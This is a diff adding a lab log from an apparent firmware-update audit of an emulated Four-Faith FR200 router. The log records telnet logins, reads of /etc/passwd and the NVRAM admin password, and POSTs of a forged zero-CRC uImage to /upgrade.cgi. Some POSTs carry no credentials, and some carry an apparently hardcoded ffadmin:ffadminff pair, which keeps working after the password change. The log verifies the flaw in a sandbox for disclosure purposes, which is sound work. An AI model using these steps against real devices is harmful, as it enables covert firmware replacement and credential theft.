@@ -1,0 +1,213 @@
+[host] forged image: 49288 bytes (64-byte uImage header: magic=0x27051956 arch=5 type=2 hcrc=0 dcrc=0 + 49224 bytes junk), md5=980058cdb6082d7fb4510e501b1cbf24
+[host] date: 2026-12-29 04:22:08 +0800
+[host] qemu: /usr/bin/qemu-system-mipsel -M malta -cpu 24Kf -accel tcg -m 256 -nodefaults -no-reboot -display none -monitor none -chardev socket,id=con,path=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Four-Faith/FR200-3x36__B04-13/_work/run/console.sock,server=on,wait=off,logfile=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Four-Faith/FR200-3x36__B04-13/_work/run/console.log -serial chardev:con -kernel /home/tangzhizhuo/datasets/kernels/vmlinux-4.19.0-21-4kc-malta -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Four-Faith/FR200-3x36__B04-13/_work/guest.cpio -append 'console=ttyS0,115200 rdinit=/lab/early panic=-1 loglevel=7' -netdev user,id=lan,restrict=on,ipv6=off,net=192.168.4.0/24,host=192.168.4.2,hostfwd=tcp:127.0.0.1:38137-192.168.4.1:80,hostfwd=tcp:127.0.0.1:51693-192.168.4.1:23 -device pcnet,netdev=lan,mac=52:54:00:04:13:01
+[http] GET /                  -                      -> None TimeoutError('timed out') | 0 body bytes | 5.01s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.08s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> None ConnectionResetError(104, 'Connection reset by peer') | 0 body bytes | 0.00s
+[http] GET /                  -                      -> 200 Ok | 1474 body bytes | 0.16s
+       page text: Router #class_title{ width:850px; text-align:center; margin:0 auto; height:100%; } /* body.gui_title { text-align:center; background:#172c49; margin:0
+[host] vendor httpd answered HTTP 200 after 49.3s
+[telnet] 127.0.0.1:51693 -> 192.168.4.1:23, login admin / admin:
+    Four-Faith v1.0 std (c) 2012 
+    Release: Dec 25 2020 10:17:05 (SVN revision: 4909M)
+    Four-Faith login: [host] >> admin
+    admin
+    Password: [host] >> admin
+    BusyBox v1.19.2 (2020-12-25 10:01:03 CST) built-in shell (ash)
+    Enter 'help' for a list of built-in commands.
+    admin@Four-Faith:~# 
+[guest] $ id
+id
+uid=0(admin) gid=0(admin) groups=0(admin)
+admin@Four-Faith:~# echo "R-""1: rc=$?"
+[guest] rc=0
+[guest] $ ls -l /proc/1/exe; uname -m
+ls -l /proc/1/exe; uname -m
+lrwxrwxrwx    1 admin    admin            0 Dec 28 20:22 /proc/1/exe -> /sbin/init
+mips
+admin@Four-Faith:~# echo "R-""2: rc=$?"
+[guest] rc=0
+[guest] $ export LD_PRELOAD=/lab/libnvram_busd.so; echo "http_passwd=$(nvram get http_passwd)"
+export LD_PRELOAD=/lab/libnvram_busd.so; echo "http_passwd=$
+(nvram get http_passwd)"
+http_passwd=bJz7PcC1rCRJQ
+admin@Four-Faith:~# echo "R-""3: rc=$?"
+[guest] rc=0
+[guest] $ ps | grep -E "httpd|telnetd|cron" | grep -v grep
+ps | grep -E "httpd|telnetd|cron" | grep -v grep
+  955 admin     1768 S    telnetd
+  965 admin     1288 S    cron
+ 3296 admin     6876 S    /usr/sbin/httpd
+admin@Four-Faith:~# echo "R-""4: rc=$?"
+[guest] rc=0
+[guest] $ netstat -ln | grep -E "^(tcp|udp)"
+netstat -ln | grep -E "^(tcp|udp)"
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:53              0.0.0.0:*               LISTEN      
+tcp        0      0 0.0.0.0:23              0.0.0.0:*               LISTEN      
+udp        0      0 0.0.0.0:53              0.0.0.0:*                           
+udp        0      0 0.0.0.0:67              0.0.0.0:*                           
+admin@Four-Faith:~# echo "R-""5: rc=$?"
+[guest] rc=0
+[guest] $ echo "http_username=$(nvram get http_username) http_passwd=$(nvram get http_passwd) telnetd_enable=$(nvram get telnetd_enable) http_wanport=$(nvram get http_wanport) remote_management=$(nvram get remote_management)"
+echo "http_username=$(nvram get http_username) http_passwd=$
+(nvram get http_passwd) telnetd_enable=$(nvram get telnetd_enable) http_wanport=
+$(nvram get http_wanport) remote_management=$(nvram get remote_management)"
+http_username=bJz7PcC1rCRJQ http_passwd=bJz7PcC1rCRJQ telnetd_enable=1 http_wanport=8088 remote_management=1
+admin@Four-Faith:~# echo "R-""6: rc=$?"
+[guest] rc=0
+[guest] $ cat /etc/passwd
+cat /etc/passwd
+admin:bJz7PcC1rCRJQ:0:0:Root User,,,:/tmp/root:/bin/sh
+reboot:bJz7PcC1rCRJQ:0:0:Root User,,,:/tmp/root:/sbin/reboot
+admin@Four-Faith:~# echo "R-""7: rc=$?"
+[guest] rc=0
+===== A. factory-default state (http_passwd = factory crypt hash) =====
+[http] GET /Upgrade.asp       -                      -> 200 Ok | 4993 body bytes | 0.19s
+[http] POST /upgrade.cgi      -                      -> 200 Ok | 1769 body bytes | 5.27s
+       page text: Four-Faith
+[http] POST /upgrade.cgi      admin:wrong-password   -> 200 Ok | 1769 body bytes | 5.70s
+       page text: Four-Faith
+[http] POST /upgrade.cgi      admin:admin            -> 200 Ok | 1769 body bytes | 5.28s
+       page text: Four-Faith
+[http] POST /upgrade.cgi      ffadmin:ffadminff      -> 200 Ok | 1769 body bytes | 6.09s
+       page text: Four-Faith
+===== B. forged uImage (zero CRC fields, junk payload) =====
+[guest] $ rm -f /sbin/write; cat > /sbin/write <<'EOF'
+#!/bin/sh
+# B04-13 lab stand-in for the flasher: the emulated board has no MTD device.
+# Records how the vendor httpd called "write" and keeps the bytes it would hand to the flash.
+echo "[lab-write] argv: write $* (pid $$)" >> /lab/write.log
+cat <"$1" >/tmp/fake_mtd_linux.bin
+echo "[lab-write] captured $(wc -c </tmp/fake_mtd_linux.bin) bytes, md5 $(md5sum </tmp/fake_mtd_linux.bin) -> /tmp/fake_mtd_linux.bin" >> /lab/write.log
+EOF
+chmod 755 /sbin/write; ls -l /sbin/write
+rm -f /sbin/write; cat > /sbin/write <<'EOF'
+> #!/bin/sh
+> # B04-13 lab stand-in for the flasher: the emulated board has no MTD device.
+> # Records how the vendor httpd called "write" and keeps the bytes it would han
+d to the flash.
+> echo "[lab-write] argv: write $* (pid $$)" >> /lab/write.log
+> cat <"$1" >/tmp/fake_mtd_linux.bin
+> echo "[lab-write] captured $(wc -c </tmp/fake_mtd_linux.bin) bytes, md5 $(md5s
+um </tmp/fake_mtd_linux.bin) -> /tmp/fake_mtd_linux.bin" >> /lab/write.log
+> EOF
+admin@Four-Faith:~# chmod 755 /sbin/write; ls -l /sbin/write
+-rwxr-xr-x    1 admin    admin          430 Dec 28 20:23 /sbin/write
+admin@Four-Faith:~# echo "R-""8: rc=$?"
+[guest] rc=0
+[http] POST /upgrade.cgi      -                      -> 200 Ok | 2852 body bytes | 0.35s
+       page text: Four-Faith
+[guest] $ cat /lab/write.log
+cat /lab/write.log
+[lab-write] argv: write /tmp/uploadB0y6g2 49152 (pid 3401)
+[lab-write] captured 49317 bytes, md5 6734e3477d6a1670d53ac42553d70cae  - -> /tmp/fake_mtd_linux.bin
+admin@Four-Faith:~# echo "R-""9: rc=$?"
+[guest] rc=0
+[guest] $ wc -c /tmp/fake_mtd_linux.bin; md5sum /tmp/fake_mtd_linux.bin; echo "--- first 49288 bytes:"; head -c 49288 /tmp/fake_mtd_linux.bin | md5sum; echo "--- bytes after the image (multipart trailer):"; tail -c 29 /tmp/fake_mtd_linux.bin | od -c | head -3; echo "--- header:"; head -c 64 /tmp/fake_mtd_linux.bin | hexdump -C | head -4
+wc -c /tmp/fake_mtd_linux.bin; md5sum /tmp/fake_mtd_linux.bi
+n; echo "--- first 49288 bytes:"; head -c 49288 /tmp/fake_mtd_linux.bin | md5sum
+; echo "--- bytes after the image (multipart trailer):"; tail -c 29 /tmp/fake_mt
+d_linux.bin | od -c | head -3; echo "--- header:"; head -c 64 /tmp/fake_mtd_linu
+x.bin | hexdump -C | head -4
+49317 /tmp/fake_mtd_linux.bin
+6734e3477d6a1670d53ac42553d70cae  /tmp/fake_mtd_linux.bin
+--- first 49288 bytes:
+980058cdb6082d7fb4510e501b1cbf24  -
+--- bytes after the image (multipart trailer):
+--- header:
+00000000  27 05 19 56 00 00 00 00  00 00 00 00 00 00 c0 48  |'..V...........H|
+00000010  80 00 10 00 80 00 f5 00  00 00 00 00 05 05 02 00  |................|
+00000020  46 4f 52 47 45 44 2d 42  30 34 2d 31 33 00 00 00  |FORGED-B04-13...|
+00000030  00 00 00 00 00 00 00 00  00 00 00 00 00 00 00 00  |................|
+admin@Four-Faith:~# echo "R-""10: rc=$?"
+[guest] rc=0
+[guest] $ ls -l /tmp/upload* /tmp/action 2>&1; echo "[/tmp/action] $(cat /tmp/action)"; echo "--- /lab/web.log:"; tail -c 500 /lab/web.log
+ls -l /tmp/upload* /tmp/action 2>&1; echo "[/tmp/action] $(c
+at /tmp/action)"; echo "--- /lab/web.log:"; tail -c 500 /lab/web.log
+-rw-r--r--    1 admin    admin            8 Dec 28 20:23 /tmp/action
+[/tmp/action] ACT_IDLE
+--- /lab/web.log:
+ioctl: No such device or address
+ioctl: No such device or address
+ioctl: No such device or address
+ioctl: No such device or address
+upgrade_ver[v0.0.0] upgrade_ver[275779848] intel_ver[275787308] 4712_ver[2008413920]
+code pattern correct!
+27,5,19,56
+uploading [4096]uploading [8192]uploading [12288]uploading [16384]uploading [20480]uploading [24576]uploading [28672]uploading [32768]uploading [36864]uploading [40960]uploading [45056]uploading [45221]admin@Four-Faith:~# echo "R-""11: rc=$?"
+[guest] rc=0
+===== E. admin password changed in NVRAM =====
+[guest] $ nvram set http_passwd Lab-Pw-2026; echo "http_passwd now: $(nvram get http_passwd)"
+nvram set http_passwd Lab-Pw-2026; echo "http_passwd now: $(
+nvram get http_passwd)"
+http_passwd now: $1$Y4ictAkB$Tr9YRhPaADZbyXnGvFIfT0
+admin@Four-Faith:~# echo "R-""12: rc=$?"
+[guest] rc=0
+[http] GET /Upgrade.asp       -                      -> 401 Unauthorized | 211 body bytes | 0.07s | Basic realm="Four-Faith"
+       page text: 401 Unauthorized 401 Unauthorized Authorization required. please note that the default username is "admin" in all newer releases
+[http] POST /upgrade.cgi      -                      -> None RemoteDisconnected('Remote end closed connection without response') | 0 body bytes | 0.04s
+[http] POST /upgrade.cgi      admin:admin            -> None RemoteDisconnected('Remote end closed connection without response') | 0 body bytes | 0.05s
+[http] POST /upgrade.cgi      admin:Lab-Pw-2026      -> 200 Ok | 1769 body bytes | 5.24s
+       page text: Four-Faith
+[http] POST /upgrade.cgi      ffadmin:ffadminff      -> 200 Ok | 1769 body bytes | 5.21s
+       page text: Four-Faith
+[guest] $ cat /lab/write.log
+cat /lab/write.log
+[lab-write] argv: write /tmp/uploadB0y6g2 49152 (pid 3401)
+[lab-write] captured 49317 bytes, md5 6734e3477d6a1670d53ac42553d70cae  - -> /tmp/fake_mtd_linux.bin
+admin@Four-Faith:~# echo "R-""13: rc=$?"
+[guest] rc=0
+===== D. real vendor write (rc) without MTD =====
+[guest] $ rm -f /sbin/write; ln -s rc /sbin/write; ls -l /sbin/write /sbin/rc; ls -l /dev/mtd* 2>&1 | head -2; cat /proc/mtd 2>&1 | head -2
+rm -f /sbin/write; ln -s rc /sbin/write; ls -l /sbin/write /
+sbin/rc; ls -l /dev/mtd* 2>&1 | head -2; cat /proc/mtd 2>&1 | head -2
+-rwxr-xr-x    1 admin    admin        84111 Jan  1  1970 /sbin/rc
+lrwxrwxrwx    1 admin    admin            2 Dec 28 20:23 /sbin/write -> rc
+admin@Four-Faith:~# echo "R-""14: rc=$?"
+[guest] rc=0
+[guest] $ printf "'V" | dd of=/tmp/uimage_test.bin bs=4 count=1 2>/dev/null; dd if=/dev/zero of=/tmp/uimage_test.bin bs=64 count=16 conv=notrunc 2>/dev/null; /sbin/write /tmp/uimage_test.bin linux; echo "vendor write rc=$?"
+printf "'V" | dd of=/tmp/uimage_test.bin bs=4 count=1 2>/dev
+/null; dd if=/dev/zero of=/tmp/uimage_test.bin bs=64 count=16 conv=notrunc 2>/de
+v/null; /sbin/write /tmp/uimage_test.bin linux; echo "vendor write rc=$?"
+kernel_rootfs: No such file or directory
+vendor write rc=255
+admin@Four-Faith:~# echo "R-""15: rc=$?"
+[guest] rc=0
+[http] POST /upgrade.cgi      ffadmin:ffadminff      -> 200 Ok | 1769 body bytes | 1.46s
+       page text: Four-Faith
+[guest] $ sleep 3; ls -l /tmp/upload* 2>&1; echo "[/tmp/action] $(cat /tmp/action)"; ps | grep -E "httpd|write" | grep -v grep; echo "--- /lab/web.log:"; tail -c 600 /lab/web.log
+sleep 3; ls -l /tmp/upload* 2>&1; echo "[/tmp/action] $(cat 
+/tmp/action)"; ps | grep -E "httpd|write" | grep -v grep; echo "--- /lab/web.log
+:"; tail -c 600 /lab/web.log
+[/tmp/action] ACT_IDLE
+   20 admin        0 IW<  [writeback]
+ 3296 admin     6880 S    /usr/sbin/httpd
+--- /lab/web.log:
+12288]uploading [16384]uploading [20480]uploading [24576]uploading [28672]uploading [32768]uploading [36864]uploading [40960]uploading [45056]uploading [45221]ioctl: No such device or address
+ioctl: No such device or address
+upgrade_ver[v0.0.0] upgrade_ver[275779848] intel_ver[275787308] 4712_ver[2008413920]
+code pattern correct!
+27,5,19,56
+uploading [4096]uploading [8192]uploading [12288]uploading [16384]uploading [20480]uploading [24576]uploading [28672]uploading [32768]uploading [36864]uploading [40960]uploading [45056]uploading [45221]ioctl: No such device or address
+admin@Four-Faith:~# echo "R-""16: rc=$?"
+[guest] rc=0
+[host] VM stopped (qemu exit 0) after 121.3s, own VM left running: False
